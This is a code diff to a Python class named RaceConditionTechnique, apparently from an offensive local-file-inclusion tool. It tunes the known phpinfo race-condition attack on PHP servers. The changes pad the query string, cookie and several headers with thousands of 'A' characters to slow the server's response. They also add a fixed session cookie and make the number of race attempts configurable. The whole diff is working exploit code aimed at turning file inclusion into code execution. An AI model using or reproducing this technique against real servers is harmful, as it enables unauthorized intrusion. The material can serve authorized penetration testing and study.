@@ -30,7 +30,8 @@ class RaceConditionTechnique(BaseTechnique):
 
     DUMMY_FILES = 30
     DUMMY_SIZE = 5000
-    MAX_ATTEMPTS = 1000
+    HEADER_PADDING = 5000
+    MAX_ATTEMPTS = 400
     LFI_THREADS = 15
 
     def test(self, parts, injection_index, http_method, param_label=None):
@@ -77,12 +78,23 @@ class RaceConditionTechnique(BaseTechnique):
         body_bytes = body.encode()
 
         uri = parsed.uri
-        if parsed.query:
-            uri += '?' + parsed.query
+        query = parsed.query or ''
+        if query:
+            uri += '?' + query
+        pad = 'A' * self.HEADER_PADDING
+
+        cookie_line = f'PHPSESSID=bttealfi; pad={pad}'
+        if cfg.target.cookie:
+            cookie_line = f'{cfg.target.cookie}; {cookie_line}'
 
         headers = (
-            f"POST {uri} HTTP/1.1\r\n"
+            f"POST {uri}{'&' if query else '?'}pad={pad} HTTP/1.1\r\n"
             f"Host: {parsed.netloc}\r\n"
+            f"Cookie: {cookie_line}\r\n"
+            f"Accept: {pad}\r\n"
+            f"Accept-Language: {pad}\r\n"
+            f"User-Agent: {pad}\r\n"
+            f"Pragma: {pad}\r\n"
             f"Content-Type: multipart/form-data; boundary={boundary}\r\n"
             f"Content-Length: {len(body_bytes)}\r\n"
             f"Connection: close\r\n"
@@ -90,10 +102,12 @@ class RaceConditionTechnique(BaseTechnique):
         )
         req_bytes = headers.encode() + body_bytes
 
-        for attempt in range(1, self.MAX_ATTEMPTS + 1):
+        max_attempts = self.config.race_count
+
+        for attempt in range(1, max_attempts + 1):
             if attempt % 50 == 0:
                 self.logger.debug(
-                    f"phpinfo race: {attempt}/{self.MAX_ATTEMPTS} attempts...")
+                    f"phpinfo race: {attempt}/{max_attempts} attempts...")
 
             result = self._phpinfo_race_attempt(
                 parsed, req_bytes, parts, idx,
@@ -110,7 +124,7 @@ class RaceConditionTechnique(BaseTechnique):
 
         self.logger.info(
             f"phpinfo race condition: failed to win the race "
-            f"in {self.MAX_ATTEMPTS} attempts")
+            f"in {max_attempts} attempts")
         return None
 
     def _phpinfo_race_attempt(self, parsed, req_bytes, parts, idx,
